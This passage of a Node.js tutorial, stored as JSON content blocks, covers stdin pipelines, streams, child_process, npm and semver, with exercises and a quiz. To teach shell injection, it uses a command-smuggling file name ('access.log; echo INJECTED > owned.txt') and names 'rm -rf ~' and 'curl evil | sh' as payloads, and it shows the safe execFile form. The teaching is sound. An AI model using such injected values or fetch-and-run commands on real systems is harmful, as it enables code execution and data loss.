+     "code": "node -e \"const m = new (require('node:events'))(); m.on('up', (h) => console.log(h)); ['router', 'pi'].forEach((h) => m.emit('up', h))\" | wc -l",
+     "out": "",
+     "anat": null,
+     "line": 710
+    }
+   ],
+   "gotchas": [
+    "An `'error'` event without a listener throws. Always handle `'error'` on sockets, servers, streams and child processes."
+   ],
+   "notes": [],
+   "line": 695
+  },
+  {
+   "t": "h",
+   "level": 3,
+   "text": "A Node script in a shell pipeline",
+   "id": "a-node-script-in-a-shell-pipeline",
+   "line": 716
+  },
+  {
+   "t": "p",
+   "text": "`process.stdin` is a Readable stream, so a Node script can sit in the middle of a zsh pipeline exactly like `awk` in [Pipes](#pipes). Data arrives in chunks of arbitrary size (often 64 KB), which can cut a line in half; `readline` reassembles them into whole lines, and `for await` consumes them one at a time.",
+   "line": 718
+  },
+  {
+   "t": "code",
+   "lang": "ascii",
+   "attrs": {},
+   "code": " cat access.log ──▶ ║pipe║ ──▶ ⟪c:process.stdin⟫ ──▶ ⟪c:readline⟫ ──▶ your loop ──▶ ⟪g:process.stdout⟫ ──▶ ║pipe║ ──▶ sort, head\n                              Readable, chunks     whole lines                Writable\n                                                       console.error ──▶ ⟪r:stderr⟫ ──▶ terminal",
+   "line": 720
+  },
+  {
+   "t": "code",
+   "lang": "file",
+   "attrs": {
+    "name": "codes.js"
+   },
+   "code": "#!/usr/bin/env node\n// codes.js: count HTTP status codes in a combined-format log read from stdin\n//   node codes.js < ~/lab/access.log      or      cat ~/lab/access.log | node codes.js\nimport readline from 'node:readline';\n\n// the reader of our stdout (head, less) may exit early: stop quietly instead of crashing\nprocess.stdout.on('error', (err) => {\n  if (err.code === 'EPIPE') process.exit(0);\n  throw err;\n});\n\nconst counts = new Map();\nconst rl = readline.createInterface({ input: process.stdin, crlfDelay: Infinity });\n\nfor await (const line of rl) { // one complete line per iteration, however the bytes arrived\n  const status = line.split('\"')[2]?.trim().split(' ')[0]; // text after the request: ' 404 782 '\n  if (!/^\\d{3}$/.test(status ?? '')) {\n    console.error(`skipping: ${line.slice(0, 40)}`);\n    continue;\n  }\n  counts.set(status, (counts.get(status) ?? 0) + 1);\n}\n\nfor (const [status, n] of [...counts].sort((a, b) => b[1] - a[1])) {\n  process.stdout.write(`${status}\\t${n}\\n`);\n}",
+   "line": 726
+  },
+  {
+   "t": "code",
+   "lang": "term",
+   "attrs": {
+    "sample": true
+   },
+   "code": "$ node codes.js < ~/lab/access.log\n200\t57\n301\t14\n401\t12\n404\t11\n304\t10\n403\t8\n302\t6\n500\t2\n$ printf 'garbage line\\n' | cat ~/lab/access.log - | node codes.js | sort -n | head -3\nskipping: garbage line\n200\t57\n301\t14\n302\t6",
+   "line": 755
+  },
+  {
+   "t": "p",
+   "text": "The `skipping:` line went to stderr, so it reached the terminal and stayed out of `sort`. Now remove the `process.stdout.on('error', ...)` block and pipe into `head -1`:",
+   "line": 772
+  },
+  {
+   "t": "code",
+   "lang": "term",
+   "attrs": {
+    "sample": true
+   },
+   "code": "$ cat ~/lab/access.log | node codes.js | head -1\n200\t57\nnode:events:497\n      throw er; // Unhandled 'error' event\n      ^\n\nError: write EPIPE",
+   "line": 774
+  },
+  {
+   "t": "p",
+   "text": "`head` exits after one line and closes the pipe. The next `write` fails with **EPIPE** (broken pipe), the stream emits `'error'`, nobody listens, and Node crashes. Classic Unix tools die silently from `SIGPIPE`; Node ignores that signal and reports the error, so a filter script handles `EPIPE` and exits 0. The crash depends on timing, which is why the handler belongs in every filter.",
+   "line": 784
+  },
+  {
+   "t": "h",
+   "level": 3,
+   "text": "Streams between files: pipeline()",
+   "id": "streams-between-files-pipeline",
+   "line": 786
+  },
+  {
+   "t": "p",
+   "text": "`pipeline` connects streams the way `|` connects processes, forwards errors from any stage, and cleans every stream up when one fails. It also applies **back-pressure**: when the writer is slow, the reader pauses, so memory use stays flat whatever the file size.",
+   "line": 788
+  },
+  {
+   "t": "code",
+   "lang": "file",
+   "attrs": {
+    "name": "gzip.js"
+   },
+   "code": "// gzip.js: compress a file through a stream pipeline (constant memory, any file size)\nimport { createReadStream, createWriteStream } from 'node:fs';\nimport { stat } from 'node:fs/promises';\nimport { pipeline } from 'node:stream/promises';\nimport { createGzip } from 'node:zlib';\n\nconst src = process.argv[2];\nif (!src) {\n  console.error('usage: node gzip.js FILE');\n  process.exit(2);\n}\nconst dest = `${src}.gz`;\n\nawait pipeline(createReadStream(src), createGzip(), createWriteStream(dest));\n\nconst [before, after] = await Promise.all([stat(src), stat(dest)]);\nconsole.log(`${src}: ${before.size} -> ${after.size} bytes (${((after.size / before.size) * 100).toFixed(1)}%)`);",
+   "line": 790
+  },
+  {
+   "t": "code",
+   "lang": "term",
+   "attrs": {
+    "sample": true
+   },
+   "code": "$ node gzip.js ~/lab/access.log\n/Users/you/lab/access.log: 13163 -> 1792 bytes (13.6%)\n$ gunzip -c ~/lab/access.log.gz | head -2\n45.33.32.156 - - [07/Oct/2026:09:14:08 +0000] \"GET /api/v1/orders HTTP/1.1\" 404 782 \"-\" \"curl/8.4.0\"\n198.51.100.8 - - [07/Oct/2026:09:14:15 +0000] \"GET /images/logo.png HTTP/1.1\" 304 0 \"-\" \"Googlebot/2.1\"\n$ node gzip.js missing.log 2>&1 | grep -m1 Error\n[Error: ENOENT: no such file or directory, open 'missing.log'] {\n$ rm ~/lab/access.log.gz",
+   "line": 810
+  },
+  {
+   "t": "p",
+   "text": "`readline.createInterface()` splits a stream into lines. `fs.createReadStream()` reads a file in chunks. `stream.pipeline()` connects streams, forwards errors and cleans up. The cards stand in the [Command reference](#node/ref-streams)."
+  },
+  {
+   "t": "h",
+   "level": 2,
+   "text": "Running other programs: node:child_process",
+   "id": "child",
+   "line": 882
+  },
+  {
+   "t": "p",
+   "text": "Sometimes the right tool already exists (`ping`, `dig`, `git`, `networksetup`). `node:child_process` starts it. There are two families, and the difference is security, not convenience.",
+   "line": 884
+  },
+  {
+   "t": "code",
+   "lang": "file",
+   "attrs": {
+    "name": "lines.js"
+   },
+   "code": "// lines.js: run wc -l on a file name supplied by the user, the unsafe way and the safe way\nimport { exec, execFile } from 'node:child_process';\nimport { promisify } from 'node:util';\n\nconst sh = promisify(exec);       // runs ONE STRING through /bin/sh\nconst run = promisify(execFile);  // runs a program with an ARRAY of arguments, no shell\n\nconst file = process.argv[2];\n\ntry {\n  const { stdout } = await sh(`wc -l ${file}`); // DANGER: file is pasted into shell code\n  console.log('exec:    ', stdout.trim());\n} catch (err) {\n  console.log('exec failed: wc exited with', err.code);\n}\n\ntry {\n  const { stdout } = await run('wc', ['-l', file]); // file is one argument, whatever it contains\n  console.log('execFile:', stdout.trim());\n} catch (err) {\n  console.log('execFile: wc exited with', err.code, '(no such file, nothing else ran)');\n}",
+   "line": 886
+  },
+  {
+   "t": "code",
+   "lang": "term",
+   "attrs": {
+    "sample": true
+   },
+   "code": "$ cd ~/lab\n$ node node/lines.js access.log\nexec:     120 access.log\nexecFile: 120 access.log\n$ node node/lines.js 'access.log; echo INJECTED > owned.txt'\nexec:     120 access.log\nexecFile: wc exited with 1 (no such file, nothing else ran)\n$ cat owned.txt\nINJECTED\n$ rm owned.txt",
+   "line": 911
+  },
+  {
+   "t": "p",
+   "text": "With `exec`, the \"file name\" was shell code: `/bin/sh` saw a `;`, ran `wc`, then ran the attacker's command. Replace `echo INJECTED` with `rm -rf ~` or `curl evil | sh` and you see the stakes. With `execFile`, the whole string was one argument to `wc`, which simply found no such file. This is **shell injection**, the same bug as `subprocess.run(..., shell=True)` in [Files and Regular Expressions](#py-files), and the rule is the same: pass an argument array and never build a command string from data.",
+   "line": 924
+  },
+  {
+   "t": "callout",
+   "kind": "danger",
+   "title": "Data never goes into a command string",
+   "blocks": [
+    {
+     "t": "p",
+     "text": "Any value that came from a user, a file, a URL or an HTTP request goes to `execFile` or `spawn` as an element of the argument array. If you need shell features (pipes, globs), do them in Node instead (`pipeline`, `readdir`), or validate the value against a strict pattern first, such as an IPv4 regex for a host.",
+     "line": 1
+    }
+   ],
+   "line": 926
+  },
+  {
+   "t": "p",
+   "text": "`child_process.execFile()` runs a program with an argument array and no shell. `child_process.exec()` runs a command string through `/bin/sh` and is never for untrusted data. `child_process.spawn()` starts a program and talks to it through streams. The cards stand in the [Command reference](#node/ref-child)."
+  },
+  {
+   "t": "h",
+   "level": 2,
+   "text": "npm: packages, package.json and scripts",
+   "id": "npm",
+   "line": 1303
+  },
+  {
+   "t": "p",
+   "text": "**npm** is three things: a registry of millions of packages at registry.npmjs.org, a command-line client, and a file format, `package.json`, that describes your project. You already have the file. Here is what `npm init -y` writes with npm 11 (npm 10 omits the last line):",
+   "line": 1305
+  },
+  {
+   "t": "code",
+   "lang": "term",
+   "attrs": {
+    "sample": true
+   },
+   "code": "$ npm init -y\nWrote to /Users/you/lab/node/package.json:\n\n{\n  \"name\": \"node\",\n  \"version\": \"1.0.0\",\n  \"description\": \"\",\n  \"main\": \"index.js\",\n  \"scripts\": {\n    \"test\": \"echo \\\"Error: no test specified\\\" && exit 1\"\n  },\n  \"keywords\": [],\n  \"author\": \"\",\n  \"license\": \"ISC\",\n  \"type\": \"commonjs\"\n}",
+   "line": 1307
+  },
+  {
+   "t": "table",
+   "head": [
+    "Field",
+    "Meaning"
+   ],
+   "rows": [
+    [
+     "`name`, `version`",
+     "identity; required only if you publish (`private: true` prevents accidental publishing)"
+    ],
+    [
+     "`type`",
+     "`module` or `commonjs`: how `.js` files in this package are loaded"
+    ],
+    [
+     "`main` / `exports`",
+     "the entry point other code gets when it imports your package"
+    ],
+    [
+     "`scripts`",
+     "named shell commands: `npm run NAME` (`test`, `start` also work without `run`) ([Scripts and watch mode](#node-servers/scripts-and-watch-mode))"
+    ],
+    [
+     "`dependencies`",
+     "packages needed at run time (Express)"
+    ],
+    [
+     "`devDependencies`",
+     "packages needed only while developing (formatters, linters, test tools)"
+    ],
+    [
+     "`engines`",
+     "Node versions you support, such as `{ \"node\": \">=22\" }`"
+    ]
+   ],
+   "title": "",
+   "line": 1326
+  },
+  {
+   "t": "p",
+   "text": "Express is a library for web servers, and [the next chapter](#node-servers) builds with it. Install it and look at what happened:",
+   "line": 1337
+  },
+  {
+   "t": "code",
+   "lang": "term",
+   "attrs": {
+    "sample": true
+   },
+   "code": "$ npm install express\nadded 65 packages, and audited 66 packages in 1s\n\n29 packages are looking for funding\n  run `npm fund` for details\n\nfound 0 vulnerabilities\n$ npm pkg get dependencies\n{\n  \"express\": \"^5.3.0\"\n}\n$ npm ls\nnode@1.0.0 /Users/you/lab/node\n└── express@5.3.0\n$ ls node_modules | wc -l\n      65",
+   "line": 1339
+  },
+  {
+   "t": "p",
+   "text": "One command, 65 packages: Express and its dependencies. npm resolved the newest matching version, unpacked the tree into `node_modules/`, added `\"express\": \"^5.3.0\"` to `package.json`, and recorded the exact tree in **package-lock.json**: each package's version, URL and `integrity` hash (SHA-512), verified on every later install. `npm uninstall express` reverses all of it.",
+   "line": 1358
+  },
+  {
+   "t": "code",
+   "lang": "ascii",
+   "attrs": {},
+   "code": " package.json   \"express\": \"^5.3.0\"       a RANGE you accept           commit it\n       │ npm install resolves\n       ▼\n package-lock.json  express 5.3.0, body-parser 2.4.0, ... + sha512 hashes     the exact TREE   commit it\n       │ npm install / npm ci downloads\n       ▼\n node_modules/  express/  body-parser/  qs/  ... 65 folders              the INSTALL   never commit it (.gitignore)",
+   "line": 1360
+  },
+  {
+   "t": "h",
+   "level": 3,
+   "text": "Semantic versions and ranges",
+   "id": "semantic-versions-and-ranges",
+   "line": 1370
+  },
+  {
+   "t": "p",
+   "text": "A version `MAJOR.MINOR.PATCH` promises: PATCH fixes bugs, MINOR adds features compatibly, MAJOR may break you. The range in `package.json` says which future versions you accept:",
+   "line": 1372
+  },
+  {
+   "t": "table",
+   "head": [
+    "Range",
+    "Means",
+    "Accepts",
+    "Rejects"
+   ],
+   "rows": [
+    [
+     "`^5.1.0` (npm's default)",
+     "same major, at least this version",
+     "5.1.0, 5.3.0",
+     "5.0.2, 6.0.0"
+    ],
+    [
+     "`~5.1.0`",
+     "same major and minor",
+     "5.1.0, 5.1.9",
+     "5.2.0"
+    ],
+    [
+     "`5.1.0`",
+     "exactly this",
+     "5.1.0",
+     "anything else"
+    ],
+    [
+     "`^0.4.2`",
+     "for 0.x, the minor is treated as major",
+     "0.4.9",
+     "0.5.0"
+    ],
+    [
+     "`>=22`",
+     "this or newer",
+     "22, 24, 26",
+     "20"
+    ]
+   ],
+   "title": "",
+   "line": 1374
+  },
+  {
+   "t": "p",
+   "text": "Here is the caret and tilde logic in a few lines. Predict the output, then run it and try `'^0.4.2'`:",
+   "line": 1383
+  },
+  {
+   "t": "code",
+   "lang": "jsrun",
+   "attrs": {},
+   "code": "const parse = (v) => v.split('.').map(Number);\n\nfunction satisfies(version, range) {\n  const [, op, base] = range.match(/^([\\^~]?)(.+)$/);\n  const [M, m, p] = parse(base);\n  const [vM, vm, vp] = parse(version);\n  const atLeast = vM > M || (vM === M && (vm > m || (vm === m && vp >= p)));\n  if (op === '') return vM === M && vm === m && vp === p;\n  if (op === '~') return atLeast && vM === M && vm === m;\n  if (M > 0) return atLeast && vM === M;            // ^1.4.2 means >=1.4.2 <2.0.0\n  if (m > 0) return atLeast && vM === 0 && vm === m; // ^0.4.2 means >=0.4.2 <0.5.0\n  return vM === 0 && vm === 0 && vp === p;          // ^0.0.3 means exactly 0.0.3\n}\n\nfor (const v of ['1.4.1', '1.4.2', '1.4.9', '1.9.0', '2.0.0']) {\n  console.log(v.padEnd(6), '^1.4.2', satisfies(v, '^1.4.2'), ' ~1.4.2', satisfies(v, '~1.4.2'));\n}",
+   "line": 1385,
+   "out": "1.4.1  ^1.4.2 false  ~1.4.2 false\n1.4.2  ^1.4.2 true  ~1.4.2 true\n1.4.9  ^1.4.2 true  ~1.4.2 true\n1.9.0  ^1.4.2 true  ~1.4.2 false\n2.0.0  ^1.4.2 false  ~1.4.2 false"
+  },
+  {
+   "t": "widget",
+   "name": "semver",
+   "args": {},
+   "line": 1385
+  },
+  {
+   "t": "p",
+   "text": "The real implementation is the `semver` package, which `npx` can run without installing it into your project:",
+   "line": 1412
+  },
+  {
+   "t": "code",
+   "lang": "term",
+   "attrs": {
+    "sample": true
+   },
+   "code": "$ npx -y semver -r '^5.1.0' 5.0.2 5.1.0 5.3.0 6.0.0\n5.1.0\n5.3.0\n$ npx -y semver -r '~5.1.0' 5.1.0 5.1.9 5.2.0\n5.1.0\n5.1.9",
+   "line": 1414
+  },
+  {
+   "t": "h",
+   "level": 3,
+   "text": "Updates, audits and the supply chain",
+   "id": "updates-audits-and-the-supply-chain",
+   "line": 1423
+  },
+  {
+   "t": "p",
+   "text": "In a scratch folder with an old Express 4 installed, `npm outdated` and `npm audit` show the two maintenance questions: what is behind, and what is known to be vulnerable.",
+   "line": 1425
+  },
+  {
+   "t": "code",
+   "lang": "term",
+   "attrs": {
+    "sample": true
+   },
+   "code": "$ npm outdated\nPackage  Current  Wanted  Latest  Location              Depended by\nexpress   4.18.2  4.22.3   5.3.0  node_modules/express  oldpkg\n$ npm audit | tail -5\n7 vulnerabilities (3 low, 1 moderate, 3 high)\n\nTo address all issues, run:\n  npm audit fix",
+   "line": 1427
+  },
+  {
+   "t": "p",
+   "text": "**Wanted** is the newest version your range allows (`npm update` goes there); **Latest** is the newest published, here a new major that needs `npm install express@5` and the migration guide. `npm audit` compares your lockfile with the GitHub advisory database; `npm audit fix` applies compatible upgrades only.",
+   "line": 1438
+  },
+  {
+   "t": "callout",
+   "kind": "danger",
+   "title": "Installing a package runs its code",
+   "blocks": [
+    {
+     "t": "p",
+     "text": "A package can bring `preinstall`, `install` and `postinstall` scripts. npm 11, which comes with Node 26, runs those of every package in the tree, with your user's permissions, before you have looked at anything. npm 12 (since summer 2026, `npm install -g npm@12`) blocks them, names the packages it stopped, and runs a script only after `npm install-scripts approve PACKAGE`. Typo-squatted names (`expresss`, `lodahs`) exist to exploit that. Check the exact name and weekly downloads on npmjs.com before adding a dependency, prefer fewer dependencies, commit `package-lock.json`, and with npm 11 consider `npm install --ignore-scripts` for packages that should not need a build step.",
+     "line": 1
+    }
+   ],
+   "line": 1440
+  },
+  {
+   "t": "p",
+   "text": "`npm init` writes a `package.json`. `npm pkg` reads or changes its fields. `npm install` installs a package and records it. `npm ci` installs exactly what the lockfile records. `npm outdated` lists newer versions. `npm audit` checks known advisories. `npx` runs a command from a package. The cards stand in the [Command reference](#node/ref-npm)."
+  },
+  {
+   "t": "h",
+   "level": 2,
+   "text": "Common mistakes",
+   "id": "mistakes",
+   "line": 2272
+  },
+  {
+   "t": "table",
+   "head": [
+    "Symptom",
+    "Cause",
+    "Fix"
+   ],
+   "rows": [
+    [
+     "`ReferenceError: require is not defined in ES module scope`",
+     "CommonJS code in an ES module",
+     "use `import`, or rename the file to `.cjs`"
+    ],
+    [
+     "`ERR_MODULE_NOT_FOUND` for `./lib/netutil`",
+     "ESM needs the file extension",
+     "`./lib/netutil.js`"
+    ],
+    [
+     "`__dirname is not defined`",
+     "ES module",
+     "`import.meta.dirname`"
+    ],
+    [
+     "`Error: write EPIPE` when piping to `head`",
+     "the reader closed the pipe early",
+     "handle `EPIPE` on `process.stdout` and exit 0"
+    ],
+    [
+     "crash on `'error'` event",
+     "no listener for `'error'` on a socket, stream or emitter",
+     "attach one"
+    ],
+    [
+     "a global package is \"missing\"",
+     "several Node installs (Homebrew plus a version manager)",
+     "`which -a node`, keep one"
+    ]
+   ],
+   "title": "",
+   "line": 2274
+  },
+  {
+   "t": "h",
+   "level": 2,
+   "text": "Practice",
+   "id": "practice",
+   "line": 2288
+  },
+  {
+   "t": "p",
+   "text": "Do these in `~/lab/node`. The Terminal exercise ends with a command that checks your result.",
+   "line": 2290
+  },
+  {
+   "t": "exercise",
+   "id": "node-ex-the-core-of-a-top-talkers-tool",
+   "title": "The core of a top-talkers tool",
+   "type": "js",
+   "lang": "javascript",
+   "task": [
+    {
+     "t": "p",
+     "text": "Write `topClients(text, n)`. `text` is a web log (combined format, one request per line, the client IP is the first field). Return an array of `[ip, count]` pairs, busiest first, at most `n` of them. Break ties by IP in ascending string order, and ignore blank lines. The starter prints the result for a five-line sample.",
+     "line": 1
+    }
+   ],
+   "hints": [
+    "Split the text on newlines, take everything before the first space, and count with a `Map`.",
+    "`[...map]` turns a Map into `[key, value]` pairs; sort with `(a, b) => b[1] - a[1] || a[0].localeCompare(b[0])`."
+   ],
+   "solution": "function topClients(text, n) {\n  const counts = new Map();\n  for (const line of text.split('\\n')) {\n    const ip = line.split(' ', 1)[0];\n    if (ip) counts.set(ip, (counts.get(ip) ?? 0) + 1);\n  }\n  return [...counts].sort((a, b) => b[1] - a[1] || a[0].localeCompare(b[0])).slice(0, n);\n}\n\nconst log = `45.33.32.156 - - [07/Oct/2026:09:14:08 +0000] \"GET /api/v1/orders HTTP/1.1\" 404 782 \"-\" \"curl/8.4.0\"\n198.51.100.8 - - [07/Oct/2026:09:14:15 +0000] \"GET /images/logo.png HTTP/1.1\" 304 0 \"-\" \"Googlebot/2.1\"\n45.33.32.156 - - [07/Oct/2026:09:15:02 +0000] \"GET /admin HTTP/1.1\" 401 365 \"-\" \"curl/8.4.0\"\n\n172.16.5.9 - - [07/Oct/2026:09:16:42 +0000] \"GET /.env HTTP/1.1\" 401 365 \"-\" \"Mozilla/5.0\"`;\nconsole.log(topClients(log, 2));",
+   "why": [
+    {
+     "t": "p",
+     "text": "The Map keeps one counter per key in insertion order, and the comparator sorts by count first and falls back to the IP only when counts tie, because `0 || x` evaluates to `x`. This pure function is the part worth testing; the next exercise wraps it in stdin and stdout.",
+     "line": 1
+    }
+   ],
+   "starter": "function topClients(text, n) {\n  // return [[ip, count], ...]\n}\n\nconst log = `45.33.32.156 - - [07/Oct/2026:09:14:08 +0000] \"GET /api/v1/orders HTTP/1.1\" 404 782 \"-\" \"curl/8.4.0\"\n198.51.100.8 - - [07/Oct/2026:09:14:15 +0000] \"GET /images/logo.png HTTP/1.1\" 304 0 \"-\" \"Googlebot/2.1\"\n45.33.32.156 - - [07/Oct/2026:09:15:02 +0000] \"GET /admin HTTP/1.1\" 401 365 \"-\" \"curl/8.4.0\"\n\n172.16.5.9 - - [07/Oct/2026:09:16:42 +0000] \"GET /.env HTTP/1.1\" 401 365 \"-\" \"Mozilla/5.0\"`;\nconsole.log(topClients(log, 2));",
+   "check": "assert(typeof topClients === 'function', 'Define a function named topClients.');\nconst sample = ['10.0.0.2 - - a', '10.0.0.1 - - b', '10.0.0.2 - - c', '', '10.0.0.3 - - d', '10.0.0.1 - - e', '10.0.0.2 - - f'].join('\\n');\nassert(JSON.stringify(topClients(sample, 2)) === JSON.stringify([['10.0.0.2', 3], ['10.0.0.1', 2]]), 'topClients(sample, 2) should be [[\"10.0.0.2\", 3], [\"10.0.0.1\", 2]].');\nassert(Array.isArray(topClients(sample, 10)) && topClients(sample, 10).length === 3, 'Blank lines must not count as a client: 3 distinct IPs.');\nassert(JSON.stringify(topClients('b x\\na x', 5)) === JSON.stringify([['a', 1], ['b', 1]]), 'Break ties by IP in ascending order.');",
+   "verify": "",
+   "stdin": "",
+   "page": "",
+   "line": 2292
+  },
+  {
+   "t": "exercise",
+   "id": "node-ex-top-js-in-a-zsh-pipeline",
+   "title": "top.js in a zsh pipeline",
+   "type": "terminal",
+   "lang": "sh",
+   "task": [
+    {
+     "t": "p",
+     "text": "Turn the previous function into `top.js`: it reads a log on **stdin**, takes an optional count argument (default 10), and prints `count ip` lines right-aligned like `uniq -c`. Exit with status 2 and a usage line on stderr when the argument is not a positive integer, and do not crash when piped into `head`. Then use it:",
+     "line": 1
+    },
+    {
+     "t": "code",
+     "lang": "sh",
+     "attrs": {},
+     "code": "cat ~/lab/access.log | node top.js 5\nnode top.js 3 < ~/lab/access.log | awk '{print $2}'\nnode top.js zero < ~/lab/access.log; echo \"status $?\"",
+     "line": 3
+    }
+   ],
+   "hints": [
+    "Combine `readline.createInterface({ input: process.stdin })` from `codes.js` with your `topClients` logic, counting line by line.",
+    "`String(count).padStart(7)` mimics the width of macOS `uniq -c`."
+   ],
+   "solution": "#!/usr/bin/env node\n// top.js: print the N busiest client IPs of a web log read on stdin\nimport readline from 'node:readline';\n\nprocess.stdout.on('error', (err) => {\n  if (err.code === 'EPIPE') process.exit(0);\n  throw err;\n});\n\nconst n = Number(process.argv[2] ?? 10);\nif (!Number.isInteger(n) || n < 1) {\n  console.error('usage: node top.js [N] < access.log');\n  process.exit(2);\n}\n\nconst counts = new Map();\nfor await (const line of readline.createInterface({ input: process.stdin, crlfDelay: Infinity })) {\n  const ip = line.split(' ', 1)[0];\n  if (ip) counts.set(ip, (counts.get(ip) ?? 0) + 1);\n}\n\nconst ranked = [...counts].sort((a, b) => b[1] - a[1] || a[0].localeCompare(b[0]));\nfor (const [ip, count] of ranked.slice(0, n)) {\n  process.stdout.write(`${String(count).padStart(7)} ${ip}\\n`);\n}",
+   "why": [
+    {
+     "t": "p",
+     "text": "The script obeys the pipeline contract from [Pipes](#pipes): data in on stdin, results on stdout, the usage message on stderr, a meaningful exit status. On this log it prints `23 45.33.32.156`, `18 185.220.101.4`, `15 203.0.113.7`, `12 198.51.100.23`, then `10 172.16.5.9`; the shell version may print `198.51.100.8` fifth instead, because two IPs tie at 10 and `sort -rn` breaks ties differently. That is why the check compares only four lines.",
+     "line": 1
+    }
+   ],
+   "starter": "",
+   "check": "",
+   "verify": "diff <(node top.js 4 < ~/lab/access.log) <(awk '{print $1}' ~/lab/access.log | sort | uniq -c | sort -rn | head -4) && echo OK",
+   "stdin": "",
+   "page": "",
+   "line": 2336
+  },
+  {
+   "t": "checkpoint",
+   "id": "node-ch-node-js-checkpoint",
+   "title": "Node.js Fundamentals checkpoint",
+   "questions": [
+    {
+     "q": "Your `package.json` has `\"type\": \"module\"`. Which file is loaded as CommonJS?",
+     "options": [
+      {
+       "text": "`server.js`",
+       "ok": false
+      },
+      {
+       "text": "`legacy.cjs`",
+       "ok": true
+      },
+      {
+       "text": "`lib/netutil.js`",
+       "ok": false
+      },
+      {
+       "text": "`config.mjs`",
+       "ok": false
+      }
+     ],
+     "answers": [],
+     "why": "The nearest `package.json` sets the default for `.js` files (ES modules here). `.cjs` always means CommonJS and `.mjs` always means ES module.",
+     "line": 2619
+    },
+    {
+     "q": "A user can choose which file `lines.js` counts. Which call is safe against shell injection?",
+     "options": [
+      {
+       "text": "`exec('wc -l ' + file)`",
+       "ok": false
+      },
+      {
+       "text": "`exec(\\`wc -l \"${file}\"\\`)`",
+       "ok": false
+      },
+      {
+       "text": "`execFile('wc', ['-l', file])`",
+       "ok": true
+      },
+      {
+       "text": "`exec('wc -l ' + file.trim())`",
+       "ok": false
+      }
+     ],
+     "answers": [],
+     "why": "`execFile` runs the program directly with an argument array; no shell parses the value. Quoting inside an `exec` string fails as soon as the value contains a quote character.",
+     "line": 2625
+    },
+    {
+     "q": "`package.json` says `\"express\": \"^5.1.0\"`. Which version can `npm update` install?",
+     "options": [
+      {
+       "text": "4.22.3",
+       "ok": false
+      },
+      {
+       "text": "6.0.0",
+       "ok": false
+      },
+      {
+       "text": "5.3.0",
+       "ok": true
+      },
+      {
+       "text": "5.0.2",
+       "ok": false
+      }
+     ],
+     "answers": [],
+     "why": "A caret range accepts any version at least 5.1.0 with the same major version: below 6.0.0 and not below 5.1.0.",
+     "line": 2643
+    }
+   ],
+   "line": 2617
+  },
+  {
+   "t": "h",
+   "level": 2,
+   "text": "Command reference",
+   "id": "reference"
+  },
+  {
+   "t": "p",
+   "text": "The cards of this chapter. They are for looking a call or a command up, not for reading in one go."
+  },
+  {
+   "t": "h",
+   "level": 3,
+   "text": "The process object",
+   "id": "ref-process"
+  },
+  {
+   "t": "cmd",
+   "name": "process.argv",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "The command-line arguments of the running process, as an array of strings.",
+   "syntax": "process.argv  →  [execPath, scriptPath, ...args]",
+   "how": [
+    {
+     "t": "p",
+     "text": "Element 0 is the absolute path of the `node` binary, element 1 the absolute path of the script, and the rest are the words zsh passed after it, already split and unquoted by the shell. Nothing is parsed: `-t 500` is two strings. Slice off the first two and parse the rest yourself or with `util.parseArgs`.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "cli",
+    "arguments"
+   ],
+   "see": [
+    "util.parseArgs()",
+    "process.env"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Destructure the arguments you expect",
+     "code": "const [host = '127.0.0.1', port = '80'] = process.argv.slice(2);\nconsole.log(`checking ${host}:${Number(port)}`);",
+     "out": "",
+     "anat": null,
+     "line": 249
+    },
+    {
+     "kind": "pipe",
+     "desc": "Pass every host in a file as arguments to one Node process",
+     "code": "cat ~/lab/hosts.txt | xargs node args.js",
+     "out": "",
+     "anat": null,
+     "line": 252
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 241
+  },
+  {
+   "t": "cmd",
+   "name": "util.parseArgs()",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "Parse short and long options plus positional arguments from process.argv, with no dependency.",
+   "syntax": "parseArgs({ options: { name: { type: 'string'|'boolean', short, default, multiple } }, allowPositionals }) → { values, positionals }",
+   "how": [
+    {
+     "t": "p",
+     "text": "Reads `process.argv.slice(2)` by default (or the `args` array you pass). Accepts `--timeout 500`, `--timeout=500`, `-t 500` and grouped booleans such as `-vq`. Unknown options throw `ERR_PARSE_ARGS_UNKNOWN_OPTION` unless you pass `strict: false`. It does not generate `--help` text; for big tools, a package such as `commander` does.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "cli",
+    "options"
+   ],
+   "see": [
+    "process.argv"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "A repeatable option",
+     "code": "import { parseArgs } from 'node:util';\nconst { values } = parseArgs({ options: { port: { type: 'string', short: 'p', multiple: true } } });\nconsole.log(values.port?.map(Number) ?? [80]);",
+     "out": "",
+     "anat": null,
+     "line": 265
+    },
+    {
+     "kind": "pipe",
+     "desc": "Generate arguments with seq and feed them to the parser",
+     "code": "node args.js $(seq -f '192.168.1.%g' 1 3) -t 200",
+     "out": "",
+     "anat": null,
+     "line": 269
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 257
+  },
+  {
+   "t": "cmd",
+   "name": "process.env",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "The environment variables of the process, as an object of strings.",
+   "syntax": "process.env.NAME    process.env.NAME ?? 'default'",
+   "how": [
+    {
+     "t": "p",
+     "text": "Node copies the environment it was started with into `process.env`. Every value is a string, so `process.env.PORT` is `'8080'`, and a missing variable is `undefined`. This is where configuration belongs (ports, hosts, tokens), because it changes per machine without touching code. Assigning to `process.env` affects only this process and the children it starts.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "config",
+    "environment"
+   ],
+   "see": [
+    "node --env-file",
+    "process.argv"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Read a port with a default and convert it",
+     "code": "const port = Number(process.env.PORT ?? 3000);",
+     "out": "",
+     "anat": null,
+     "line": 282
+    },
+    {
+     "kind": "pipe",
+     "desc": "Set a variable for one run and read it back through a pipe",
+     "code": "export PORT=8080 && node -p 'process.env.PORT' | xargs -I {} echo \"server would use port {}\"",
+     "out": "",
+     "anat": null,
+     "line": 284
+    }
+   ],
+   "gotchas": [
+    "`process.env.DEBUG = false` stores the string `'false'`, which is truthy. Compare strings: `process.env.DEBUG === '1'`."
+   ],
+   "notes": [],
+   "line": 274
+  },
+  {
+   "t": "cmd",
+   "name": "process.exitCode",
+   "cat": "web-node",
+   "os": "node",
